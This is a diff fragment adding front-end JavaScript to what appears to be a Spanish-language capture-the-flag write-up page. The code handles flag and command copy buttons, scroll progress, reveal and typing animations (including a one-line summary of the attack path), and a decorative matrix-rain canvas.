+        b.textContent = targetId ? '✓ Copiada' : '✓ copiado';
+        copyStatus.textContent = targetId === 'user-flag' ? 'Flag de usuario copiada.' : targetId === 'root-flag' ? 'Flag de root copiada.' : 'Comando copiado.';
+      } else {
+        var target = targetId && document.getElementById(targetId);
+        if(target){
+          var range = document.createRange();
+          range.selectNodeContents(target);
+          var selection = window.getSelection();
+          selection.removeAllRanges();
+          selection.addRange(range);
+        }
+        b.textContent = target ? 'Texto seleccionado' : 'No se pudo copiar';
+        copyStatus.textContent = target ? 'La flag está seleccionada. Pulsa Ctrl+C o usa la opción Copiar de tu dispositivo.' : 'Selecciona el comando y usa la opción Copiar de tu dispositivo.';
+      }
+      resetTimer = setTimeout(function(){ b.textContent = originalLabel; }, 2200);
+    });
+  });
+
+
+(function(){
+  var rm = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  var prog = document.getElementById('prog');
+  addEventListener('scroll', function(){
+    var h = document.documentElement;
+    var sc = (h.scrollTop)/(h.scrollHeight - h.clientHeight);
+    prog.style.width = (sc*100)+'%';
+  }, {passive:true});
+  var io = new IntersectionObserver(function(es){
+    es.forEach(function(e){ if(e.isIntersecting){ e.target.classList.add('in'); io.unobserve(e.target);} });
+  }, {threshold:.12, rootMargin:'0px 0px -8% 0px'});
+  document.querySelectorAll('.reveal').forEach(function(el){ io.observe(el); });
+  var el = document.getElementById('typed');
+  var txt = 'Key-vault API → IDOR → regex oracle → SSH → /etc/passwd → root.';
+  if(rm){ el.textContent = txt; el.classList.remove('type-caret'); }
+  else { var i=0; (function t(){ if(i<=txt.length){ el.textContent = txt.slice(0,i++); setTimeout(t, 28);} })(); }
+  function runCount(elm){
+    var target = +elm.dataset.count, suf = elm.dataset.suffix||'', d=1100, s=performance.now();
+    if(rm){ elm.textContent = target+suf; return; }
+    (function step(now){ var p=Math.min((now-s)/d,1); elm.textContent = Math.round(p*target)+ (p===1?suf:''); if(p<1) requestAnimationFrame(step); })(s);
+  }
+  var cio = new IntersectionObserver(function(es){ es.forEach(function(e){ if(e.isIntersecting){ runCount(e.target); cio.unobserve(e.target);} }); }, {threshold:.6});
+  document.querySelectorAll('[data-count]').forEach(function(c){ cio.observe(c); });
+  document.querySelectorAll('.spot').forEach(function(card){
+    card.addEventListener('pointermove', function(ev){
+      var r = card.getBoundingClientRect();
+      card.style.setProperty('--mx', (ev.clientX-r.left)+'px');
+      card.style.setProperty('--my', (ev.clientY-r.top)+'px');
+    });
+  });
+  if(!rm){
+    var cv = document.querySelector('canvas.matrix'), ctx = cv.getContext('2d');
+    function size(){ cv.width = innerWidth; cv.height = innerHeight; }
+    size(); addEventListener('resize', size);
+    var chars = '01<>/\\{}#$*ABCDEF'.split(''), fs=14, cols, drops;
+    function init(){ cols = Math.floor(cv.width/fs); drops = Array(cols).fill(1); }
+    init(); addEventListener('resize', init);
+    (function draw(){
+      ctx.fillStyle='rgba(0,0,0,.08)'; ctx.fillRect(0,0,cv.width,cv.height);
+      ctx.fillStyle='#00ff41'; ctx.font=fs+'px monospace';
+      for(var i=0;i<drops.length;i++){
+        ctx.fillText(chars[Math.floor(Math.random()*chars.length)], i*fs, drops[i]*fs);
+        if(drops[i]*fs > cv.height && Math.random()>.975) drops[i]=0;
+        drops[i]++;
+      }
+      setTimeout(function(){ requestAnimationFrame(draw); }, 55);
+    })();
+  }
+})();
+</script>
+</body>
+</html>
